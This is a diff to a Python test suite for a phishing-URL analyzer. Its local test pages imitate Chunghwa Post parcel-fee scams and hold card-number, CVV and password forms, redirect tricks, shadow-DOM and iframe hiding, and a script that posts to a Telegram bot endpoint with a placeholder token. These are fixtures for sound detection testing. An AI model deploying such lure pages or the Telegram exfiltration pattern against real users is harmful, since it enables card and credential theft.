@@ -78,7 +78,7 @@ def test_scm_02_03_domain_intel_and_hosting() -> None:
 
     assert check_scm_03_tld_and_hosting({"scan": {"final_url": "https://pay-bill.top"}}).verdict == "FAIL"
     assert check_scm_03_tld_and_hosting({"scan": {"final_url": "https://phish.trycloudflare.com"}}).verdict == "FAIL"
-    # 免費平台無敏感表單不誤殺
+    # 免費平台無敏感表單不誤判
     assert check_scm_03_tld_and_hosting({"scan": {"final_url": "https://zhfju.github.io/articles", "dom_summary": {"input_fields": [{"type": "search", "name": "q"}]}}}).verdict == "PASS"
     # 免費平台含密碼/卡號則判 FAIL
     assert check_scm_03_tld_and_hosting({"scan": {"final_url": "https://login-fake.pages.dev", "dom_summary": {"input_fields": [{"type": "password", "name": "pw"}]}}}).verdict == "FAIL"
@@ -106,7 +106,7 @@ def test_scm_04_to_07_url_structure() -> None:
 
 
 def test_scm_08_to_14_content_and_intent() -> None:
-    # SCM-08 品牌宣稱與新聞文章免誤殺
+    # SCM-08 品牌宣稱與新聞文章免誤判
     assert check_scm_08_brand_impersonation({"scan": {"final_url": "https://evil.com", "dom_summary": {"title": "中華郵政全球資訊網", "buttons_text": ["立即繳費"]}}}).verdict == "FAIL"
     assert check_scm_08_brand_impersonation({"scan": {"final_url": "https://news.example.com", "dom_summary": {"title": "中華郵政防詐提醒民眾新聞報導", "buttons_text": []}}}).verdict == "PASS"
 
@@ -550,6 +550,291 @@ def test_config_reputation_apis_and_locked_ollama_report(monkeypatch, tmp_path) 
     with pytest.raises(HTTPException) as exc_info:
         endpoints["/api/report"](web_app.ReportRequest(analysis_id="0" * 32, provider="ollama"), fake_req)
     assert exc_info.value.status_code == 403
+
+
+def _start_ephemeral_test_http(routes: dict[str, tuple[int, dict[str, str], str]]):
+    from http.server import BaseHTTPRequestHandler, HTTPServer
+    import threading
+
+    class Handler(BaseHTTPRequestHandler):
+        def do_GET(self) -> None:
+            path = self.path.split("?", 1)[0]
+            status, headers, body = routes.get(path, (404, {}, "<h1>404</h1>"))
+            self.send_response(status)
+            self.send_header("Content-Type", "text/html; charset=utf-8")
+            for k, v in headers.items():
+                self.send_header(k, v)
+            self.end_headers()
+            self.wfile.write(body.encode("utf-8"))
+
+        def log_message(self, format: str, *args) -> None:
+            pass
+
+    server = HTTPServer(("127.0.0.1", 0), Handler)
+    thread = threading.Thread(target=server.serve_forever, daemon=True)
+    thread.start()
+    return server, server.server_address[1]
+
+
+def test_scanner_delayed_redirect_and_meta_refresh_convergence() -> None:
+    from analyzer.engine import analyze_url
+
+    decoy_text = "系統正在為您進行連線環境安全核對，請稍候片刻切勿關閉瀏覽視窗，核對完成後將自動帶您前往中華郵政包裹查詢系統。" * 2
+    routes = {
+        "/decoy-js": (
+            200,
+            {},
+            f"<!DOCTYPE html><html><head><title>安全連線驗證</title></head><body><p>{decoy_text}</p>"
+            "<script>setTimeout(() => { window.location.href = '/landed-card'; }, 1500);</script></body></html>",
+        ),
+        "/meta-slow": (
+            200,
+            {},
+            "<!DOCTYPE html><html><head><meta http-equiv='refresh' content='8;url=/landed-card'>"
+            "<title>跳轉中</title></head><body><p>將於數秒後自動跳轉，請稍候...</p></body></html>",
+        ),
+        "/landed-card": (
+            200,
+            {},
+            "<!DOCTYPE html><html lang='zh-Hant'><head><title>中華郵政包裹查詢</title></head><body>"
+            "<h1>補繳運費</h1><form action='/collect' method='POST'>"
+            "<input name='card_number' placeholder='信用卡卡號'></form></body></html>",
+        ),
+    }
+    server, port = _start_ephemeral_test_http(routes)
+    try:
+        res_js = analyze_url(f"http://127.0.0.1:{port}/decoy-js", allow_local=True, capture_screenshot=False)
+        assert res_js["scan"]["final_url"].endswith("/landed-card")
+        assert any(f.get("name") == "card_number" for f in res_js["scan"]["dom_summary"]["input_fields"])
+        assert {f["rule_id"]: f["verdict"] for f in res_js["findings"]}["SCM-09"] == "FAIL"
+
+        res_meta = analyze_url(f"http://127.0.0.1:{port}/meta-slow", allow_local=True, capture_screenshot=False)
+        assert res_meta["scan"]["final_url"].endswith("/landed-card")
+        assert any(h.get("method") == "META_REFRESH" for h in res_meta["scan"]["redirect_chain"])
+        assert {f["rule_id"]: f["verdict"] for f in res_meta["findings"]}["SCM-09"] == "FAIL"
+    finally:
+        server.shutdown()
+
+
+def test_scanner_spa_async_render_iframe_and_shadow_dom() -> None:
+    from analyzer.engine import analyze_url
+
+    routes: dict[str, tuple[int, dict[str, str], str]] = {}
+    server, port = _start_ephemeral_test_http(routes)
+    routes["/spa-iframe"] = (
+        200,
+        {},
+        "<!DOCTYPE html><html><head><title>帳戶驗證中心</title></head><body>"
+        "<div id='app'>載入驗證介面中...</div>"
+        "<script>"
+        f"setTimeout(() => {{"
+        f"  fetch('/spa-fragment').then(r => r.text()).then(() => {{"
+        f"    const host = document.getElementById('app');"
+        f"    const shadow = host.attachShadow({{mode: 'open'}});"
+        f"    shadow.innerHTML = \"<input type='password' name='shadow_pwd' placeholder='請輸入密碼'>\";"
+        f"    const ifr = document.createElement('iframe');"
+        f"    ifr.src = 'http://localhost:{port}/iframe-card';"
+        f"    ifr.width = '400'; ifr.height = '240';"
+        f"    document.body.appendChild(ifr);"
+        f"  }});"
+        f"}}, 400);"
+        "</script></body></html>",
+    )
+    routes["/spa-fragment"] = (200, {}, "ok")
+    routes["/iframe-card"] = (
+        200,
+        {},
+        "<!DOCTYPE html><html><body><form action='/steal' method='POST'>"
+        "<label for='cvv'>安全碼</label><input id='cvv' name='card_cvv' autocomplete='cc-csc'>"
+        "</form></body></html>",
+    )
+
+    try:
+        res = analyze_url(f"http://127.0.0.1:{port}/spa-iframe", allow_local=True, capture_screenshot=False)
+        dom = res["scan"]["dom_summary"]
+        field_names = {f.get("name") for f in dom["input_fields"]}
+        assert "shadow_pwd" in field_names
+        assert "card_cvv" in field_names
+        assert any(fr.get("cross_origin") is True for fr in dom.get("iframe_sources") or [])
+        verdicts = {f["rule_id"]: f["verdict"] for f in res["findings"]}
+        assert verdicts["SCM-09"] == "FAIL"
+        assert verdicts["SCM-14"] == "FAIL"
+    finally:
+        server.shutdown()
+
+
+def test_scanner_telegram_exfil_redaction_and_dual_focus_screenshot() -> None:
+    from analyzer.engine import analyze_url
+    from analyzer.scanner import scrub_text_secrets
+
+    raw_bot_url = "https://api.telegram.org/bot987654321:AAFakeSecretTokenXYZ123456/sendMessage"
+    masked = scrub_text_secrets(raw_bot_url)
+    assert "AAFakeSecretTokenXYZ123456" not in masked
+    assert "<REDACTED>" in masked
+    assert scrub_text_secrets(masked) == masked
+
+    routes = {
+        "/tg-long": (
+            200,
+            {},
+            "<!DOCTYPE html><html><head><title>會員紅利兌換</title></head><body>"
+            "<div style='height:1250px;padding:24px;'>活動說明：請往下滑動填寫領取資訊。</div>"
+            "<div><label for='cc'>信用卡號</label><input id='cc' name='card_number' placeholder='請輸入卡號'></div>"
+            f"<script>function sendIt(){{ fetch('{raw_bot_url}', {{method:'POST', body:'x'}}); }}</script>"
+            "</body></html>",
+        ),
+    }
+    server, port = _start_ephemeral_test_http(routes)
+    try:
+        res = analyze_url(f"http://127.0.0.1:{port}/tg-long", allow_local=True, capture_screenshot=True)
+        scan = res["scan"]
+        endpoints = scan["dom_summary"].get("suspicious_endpoints") or []
+        assert any(ep.get("kind") == "telegram_bot" and "<REDACTED>" in ep.get("endpoint", "") for ep in endpoints)
+        assert all("AAFakeSecretTokenXYZ123456" not in ep.get("endpoint", "") for ep in endpoints)
+        assert scan.get("screenshot_b64")
+        assert scan.get("focus_screenshot_b64")
+        assert scan["focus_screenshot_b64"] != scan["screenshot_b64"]
+        assert {f["rule_id"]: f["verdict"] for f in res["findings"]}["SCM-14"] == "FAIL"
+    finally:
+        server.shutdown()
+
+
+def test_scanner_cta_step2_probe_and_captcha_safety_gate() -> None:
+    from analyzer.engine import analyze_url
+
+    routes = {
+        "/cta-lure": (
+            200,
+            {},
+            "<!DOCTYPE html><html lang='zh-Hant'><head><title>中華郵政包裹派送通知</title></head><body>"
+            "<p>您的包裹地址不詳暫停配送，請立即點擊確認並補繳 35 元運費。</p>"
+            "<a href='/cta-step2-card'>立即補繳運費</a></body></html>",
+        ),
+        "/cta-step2-card": (
+            200,
+            {},
+            "<!DOCTYPE html><html lang='zh-Hant'><head><title>線上刷卡驗證</title></head><body>"
+            "<form action='/pay' method='POST'><input name='card_number' placeholder='信用卡卡號'></form></body></html>",
+        ),
+        "/captcha-protected": (
+            200,
+            {},
+            "<!DOCTYPE html><html><head><title>Turnstile Check</title></head><body>"
+            "<p>Please verify you are human (cf-chl)</p><a href='/cta-step2-card'>立即驗證</a></body></html>",
+        ),
+    }
+    server, port = _start_ephemeral_test_http(routes)
+    try:
+        res_cta = analyze_url(f"http://127.0.0.1:{port}/cta-lure", allow_local=True, capture_screenshot=False)
+        diag = res_cta["scan"]["render_diagnostics"]
+        assert diag["cta_probe"]["attempted"] is True
+        assert res_cta["scan"]["final_url"].endswith("/cta-step2-card")
+        assert any(f.get("name") == "card_number" for f in res_cta["scan"]["dom_summary"]["input_fields"])
+        verdicts = {f["rule_id"]: f["verdict"] for f in res_cta["findings"]}
+        assert verdicts["SCM-08"] == "FAIL"
+        assert verdicts["SCM-09"] == "FAIL"
+
+        res_cap = analyze_url(f"http://127.0.0.1:{port}/captcha-protected", allow_local=True, capture_screenshot=False)
+        assert res_cap["scan"]["render_diagnostics"]["cta_probe"]["attempted"] is False
+        assert res_cap["scan"]["render_diagnostics"]["cta_probe"]["reason"] == "captcha_or_waf_present"
+        assert res_cap["scan"]["final_url"].endswith("/captcha-protected")
+    finally:
+        server.shutdown()
+
+
+def test_mobile_device_auto_and_dual_image_llm_dispatch(monkeypatch) -> None:
+    from analyzer.engine import analyze_input
+    from analyzer.llm import generate_security_report
+    import app as web_app
+
+    # 1. app.py Telegram/Discord 遮罩檢查
+    assert "<REDACTED>" in web_app.scrub("https://discord.com/api/webhooks/123456789/SuperSecretTokenXYZ123")
+    assert "SuperSecretTokenXYZ123" not in web_app.scrub("https://discord.com/api/webhooks/123456789/SuperSecretTokenXYZ123")
+
+    # 2. 簡訊帶連結在 auto 視角下自動套用手機視角 (412x839)，可捕捉手機限定顯示之內容
+    routes = {
+        "/m-page": (
+            200,
+            {},
+            "<!DOCTYPE html><html><head>"
+            "<meta name='viewport' content='width=device-width, initial-scale=1'>"
+            "<style>.mobile-only{display:block}@media(min-width:600px){.mobile-only{display:none}}</style>"
+            "<title>行動通知</title></head><body>"
+            "<p>測試行動版視角渲染。</p>"
+            "<div class='mobile-only'>手機限定顯示：請驗證您的身分</div>"
+            "</body></html>",
+        )
+    }
+    server, port = _start_ephemeral_test_http(routes)
+    try:
+        sms_res = analyze_input(
+            f"【通知】請查看您的明細 http://127.0.0.1:{port}/m-page",
+            allow_local=True,
+            capture_screenshot=False,
+            device_profile="auto",
+        )
+        assert sms_res["scan"]["device_profile"] == "mobile"
+        assert sms_res["scan"]["dom_summary"]["visual_metrics"]["viewport_width"] == 412
+        assert "手機限定顯示" in sms_res["scan"]["dom_summary"]["visible_text"]
+    finally:
+        server.shutdown()
+
+    # 3. 雙圖多模態派發至 Gemini
+    captured: dict = {}
+
+    def mock_call_llm_json(
+        system_prompt,
+        user_prompt,
+        provider="auto",
+        model=None,
+        timeout=45.0,
+        image_b64=None,
+        image_mime=None,
+        extra_images=None,
+    ):
+        captured["image_b64"] = image_b64
+        captured["extra_images"] = extra_images
+        captured["user_prompt"] = user_prompt
+        return (
+            {
+                "overall_risk_level": "HIGH",
+                "verdict_headline": "跨框架與雙圖確認釣魚表單",
+                "summary": "頁面於下方區域索取卡號並企圖透過 Telegram Bot 送出。",
+                "visual_observation": "網頁上方誘導且第二張焦點截圖顯示信用卡欄位。",
+                "recommended_action": "請立即關閉頁面。",
+            },
+            {"provider": "gemini", "model": "gemini-3-flash-preview", "multimodal_vision": True, "elapsed_sec": 1.1},
+        )
+
+    monkeypatch.setattr("analyzer.llm.call_llm_json", mock_call_llm_json)
+    analysis = {
+        "input_mode": "url_only",
+        "audit_completeness": "COMPLETE",
+        "scan": {
+            "input_url": "https://evil.top",
+            "final_url": "https://evil.top",
+            "screenshot_b64": "bWFpbl9pbWc=",
+            "screenshot_mime": "image/jpeg",
+            "focus_screenshot_b64": "Zm9jdXNfaW1n",
+            "focus_screenshot_mime": "image/jpeg",
+            "render_diagnostics": {"device_profile": "mobile", "settle_ms": 420},
+            "dom_summary": {
+                "title": "測試",
+                "iframe_sources": [{"url": "https://steal.top/f", "cross_origin": True}],
+                "suspicious_endpoints": [{"kind": "telegram_bot", "endpoint": "https://api.telegram.org/bot1:<REDACTED>"}],
+                "visual_metrics": {"image_heavy_low_text": True},
+            },
+        },
+        "summary": {"FAIL": 1, "PASS": 13, "UNKNOWN": 0, "N/A": 0},
+        "findings": [],
+    }
+    report = generate_security_report(analysis, provider="auto")
+    assert captured["image_b64"] == "bWFpbl9pbWc="
+    assert captured["extra_images"] == [("Zm9jdXNfaW1n", "image/jpeg")]
+    assert "focus_screenshot_attached" in captured["user_prompt"]
+    assert "telegram_bot" in captured["user_prompt"]
+    assert report["overall_risk_level"] == "HIGH"
+
 
 
 
